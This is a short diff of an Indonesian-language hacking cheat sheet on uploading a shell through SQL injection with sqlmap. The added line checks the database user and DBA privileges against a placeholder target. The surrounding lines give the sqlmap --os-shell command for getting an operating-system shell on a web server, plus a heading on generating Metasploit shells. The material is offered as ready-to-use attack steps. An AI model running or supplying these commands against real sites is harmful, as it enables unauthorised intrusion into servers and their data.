@@ -165,6 +165,7 @@ Generate Shell Metasploit
 ```
 ***
 ### [<] Cara Upload Shell Menggunakan SQLMAP :
+* Check User `sqlmap -u http://DomainTarget/index.php?id=1 --current-user --is-dba` Jika current user is `DBA:    False` Maka Ada Problem `[07:26:50] [WARNING] potential permission problems detected ('command denied')`
 * Tambahkan --os-shell pada akhir command SQLMap
 `sqlmap -u http://DomainTarget.com/index.php?id=21 -D Database --os-shell`
 SQLMap akan memberi kita pilihan, bahasa apa yang disupport oleh web server tersebut. 
